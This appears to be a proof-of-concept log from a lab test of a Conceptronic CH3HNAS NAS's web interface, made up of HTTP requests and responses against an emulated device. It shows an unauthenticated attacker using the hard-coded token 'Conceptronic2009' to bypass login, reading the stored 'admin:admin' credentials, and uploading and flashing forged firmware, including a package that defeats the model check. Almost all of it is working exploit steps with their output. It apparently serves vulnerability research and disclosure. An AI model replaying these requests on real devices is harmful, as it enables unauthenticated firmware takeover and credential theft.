@@ -1,0 +1,171 @@
+# B10-08 PoC transcript 2026-12-29T11:29:22+0800 - guest http://192.168.0.35/ via 127.0.0.1:60399
+# Each request is sent by a plain HTTP client: no cookie, no login, no credentials.
+[11:29:49] 00_get_index: GET /
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.12 s, 212 body bytes
+[11:29:49] 01_gate_no_token: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/forged.tar&1798514989823
+    same request without the static token
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.31 s, 319 body bytes
+    ---- no token: response body after the constant <BODY> header ----
+    | <script type=text/javascript>document.cookie = "2L:";</script>
+    | <script type=text/javascript>location.replace ('/login.htm');</script>
+[11:29:50] 02_gate_token_no_cookie: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/forged.tar&1798514990131&Conceptronic2009
+    static token appended, still no cookie/session
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.29 s, 203 body bytes
+    ---- token, no cookie (no package uploaded yet -> vendor answers "no"): response body after the constant <BODY> header ----
+    | no
+    | </BODY></HTML>
+[11:29:50] 03_login_cgi_webmaster: GET /cgi-bin/login.cgi?webmaster&1&Conceptronic2009
+    what login.js fetches and compares in the browser
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.28 s, 96 body bytes
+    ---- stored web credentials: response body after the constant <BODY> header ----
+    | admin:admin
+    | </BODY></HTML>
+[11:29:50] upload_forged: POST /cgi-bin/upload
+    multipart body 583832 bytes, file forged.tar sha256 14f623a6207dd154...
+    request header: Content-Type: multipart/form-data; boundary=B10-08-boundary
+    request header: Content-Length: 583832
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 63.92 s, 101 body bytes
+    ---- upload: response body after the constant <BODY> header ----
+    | <SCRIPT LANGUAGE='JavaScript'>document.location='/firmware_upgrade.htm?path=/tmp/forged.tar'</SCRIPT>
+[11:30:54] decompression_forged: GET /cgi-bin/setup.cgi?Decompression&/tmp/forged.tar&1798515054633&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 1.14 s, 390 body bytes
+    ---- Decompression: response body after the constant <BODY> header ----
+    | uImage.bin
+    | uImage.md5sum
+    | bootfs.bin
+    | bootfs.bin.md5sum
+    | filesystem.bin
+    | filesystem.bin.md5sum
+    | project.txt
+    | [lab mount shim] ext2 export of etc/model from /tmp/.tempByMapower/test rc=0: CH3HNAS
+    | </BODY></HTML>
+[11:30:55] kernel_upgrade_forged: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/forged.tar&1798515055772&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.48 s, 722 body bytes
+[11:30:56] bootfs_upgrade_forged: GET /cgi-bin/setup.cgi?Bootfs_upgrade&/tmp/forged.tar&1798515056251&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.51 s, 722 body bytes
+[11:30:56] filesystem_upgrade_forged: GET /cgi-bin/setup.cgi?FileSystem_upgrade&/tmp/forged.tar&1798515056760&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.5 s, 730 body bytes
+    ---- kernel: response body after the constant <BODY> header ----
+    | [lab flashcp stand-in] called as: /bin/flashcp uImage.bin /dev/mtd1
+    | [lab flashcp stand-in] caller identity:
+    | [lab flashcp stand-in] source file md5: 114664fcbe312b4c29a380c17d35fc24  uImage.bin
+    | [lab flashcp stand-in] source size:  bytes; mtd device: ls: /dev/mtd1: No such file or directory
+    | While trying to open /dev/mtd1 for read/write access: No such file or directory
+    | [lab flashcp stand-in] vendor flashcp exit status: 1
+    | [lab flashcp stand-in] emulating a successful write (lab only: no MTD device in this VM)
+    | -finish-
+    | </BODY></HTML>
+    ---- bootfs: response body after the constant <BODY> header ----
+    | [lab flashcp stand-in] called as: /bin/flashcp bootfs.bin /dev/mtd2
+    | [lab flashcp stand-in] caller identity:
+    | [lab flashcp stand-in] source file md5: b06516ee3670d4fab599de8011d9a4a0  bootfs.bin
+    | [lab flashcp stand-in] source size:  bytes; mtd device: ls: /dev/mtd2: No such file or directory
+    | While trying to open /dev/mtd2 for read/write access: No such file or directory
+    | [lab flashcp stand-in] vendor flashcp exit status: 1
+    | [lab flashcp stand-in] emulating a successful write (lab only: no MTD device in this VM)
+    | -finish-
+    | </BODY></HTML>
+    ---- filesystem: response body after the constant <BODY> header ----
+    | [lab flashcp stand-in] called as: /bin/flashcp filesystem.bin /dev/mtd3
+    | [lab flashcp stand-in] caller identity:
+    | [lab flashcp stand-in] source file md5: 07b10bd56322d86b8383db0d6be3bd36  filesystem.bin
+    | [lab flashcp stand-in] source size:  bytes; mtd device: ls: /dev/mtd3: No such file or directory
+    | While trying to open /dev/mtd3 for read/write access: No such file or directory
+    | [lab flashcp stand-in] vendor flashcp exit status: 1
+    | [lab flashcp stand-in] emulating a successful write (lab only: no MTD device in this VM)
+    | -finish-
+    | </BODY></HTML>
+[11:30:57] upload_tampered: POST /cgi-bin/upload
+    multipart body 583834 bytes, file tampered.tar sha256 56919fe2bb26a281...
+    request header: Content-Type: multipart/form-data; boundary=B10-08-boundary
+    request header: Content-Length: 583834
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 65.46 s, 103 body bytes
+    ---- upload: response body after the constant <BODY> header ----
+    | <SCRIPT LANGUAGE='JavaScript'>document.location='/firmware_upgrade.htm?path=/tmp/tampered.tar'</SCRIPT>
+[11:32:02] decompression_tampered: GET /cgi-bin/setup.cgi?Decompression&/tmp/tampered.tar&1798515122733&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.89 s, 390 body bytes
+[11:32:03] kernel_upgrade_tampered: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/tampered.tar&1798515123628&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.39 s, 206 body bytes
+    ---- Decompression: response body after the constant <BODY> header ----
+    | uImage.bin
+    | uImage.md5sum
+    | bootfs.bin
+    | bootfs.bin.md5sum
+    | filesystem.bin
+    | filesystem.bin.md5sum
+    | project.txt
+    | [lab mount shim] ext2 export of etc/model from /tmp/.tempByMapower/test rc=0: CH3HNAS
+    | </BODY></HTML>
+    ---- Kernel_upgrade: response body after the constant <BODY> header ----
+    | error
+    | </BODY></HTML>
+[11:32:04] upload_othermodel: POST /cgi-bin/upload
+    multipart body 30876 bytes, file othermodel.tar sha256 21dcfc1c0fd33a26...
+    request header: Content-Type: multipart/form-data; boundary=B10-08-boundary
+    request header: Content-Length: 30876
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 1.51 s, 105 body bytes
+    ---- upload: response body after the constant <BODY> header ----
+    | <SCRIPT LANGUAGE='JavaScript'>document.location='/firmware_upgrade.htm?path=/tmp/othermodel.tar'</SCRIPT>
+[11:32:05] decompression_othermodel: GET /cgi-bin/setup.cgi?Decompression&/tmp/othermodel.tar&1798515125533&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.76 s, 354 body bytes
+[11:32:06] kernel_upgrade_othermodel: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/othermodel.tar&1798515126291&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.48 s, 206 body bytes
+    ---- Decompression: response body after the constant <BODY> header ----
+    | uImage.bin
+    | uImage.md5sum
+    | bootfs.bin
+    | bootfs.bin.md5sum
+    | project.txt
+    | [lab mount shim] ext2 export of etc/model from /tmp/.tempByMapower/test rc=0: OTHERNAS
+    | </BODY></HTML>
+    ---- Kernel_upgrade: response body after the constant <BODY> header ----
+    | error
+    | </BODY></HTML>
+[11:32:06] upload_bypass: POST /cgi-bin/upload
+    multipart body 30872 bytes, file bypass.tar sha256 5dfb1db035944b33...
+    request header: Content-Type: multipart/form-data; boundary=B10-08-boundary
+    request header: Content-Length: 30872
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 1.5 s, 101 body bytes
+    ---- upload: response body after the constant <BODY> header ----
+    | <SCRIPT LANGUAGE='JavaScript'>document.location='/firmware_upgrade.htm?path=/tmp/bypass.tar'</SCRIPT>
+[11:32:08] decompression_bypass: GET /cgi-bin/setup.cgi?Decompression&/tmp/bypass.tar&1798515128278&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.69 s, 361 body bytes
+[11:32:08] kernel_upgrade_bypass: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/bypass.tar&1798515128967&Conceptronic2009
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.53 s, 722 body bytes
+    ---- Decompression: response body after the constant <BODY> header ----
+    | uImage.bin
+    | uImage.md5sum
+    | bootfs.bin
+    | bootfs.bin.md5sum
+    | project.txt
+    | model/
+    | [lab mount shim] ext2 export of etc/model from /tmp/.tempByMapower/test rc=0: OTHERNAS
+    | </BODY></HTML>
+    ---- Kernel_upgrade: response body after the constant <BODY> header ----
+    | [lab flashcp stand-in] called as: /bin/flashcp uImage.bin /dev/mtd1
+    | [lab flashcp stand-in] caller identity:
+    | [lab flashcp stand-in] source file md5: 114664fcbe312b4c29a380c17d35fc24  uImage.bin
+    | [lab flashcp stand-in] source size:  bytes; mtd device: ls: /dev/mtd1: No such file or directory
+    | While trying to open /dev/mtd1 for read/write access: No such file or directory
+    | [lab flashcp stand-in] vendor flashcp exit status: 1
+    | [lab flashcp stand-in] emulating a successful write (lab only: no MTD device in this VM)
+    | -finish-
+    | </BODY></HTML>
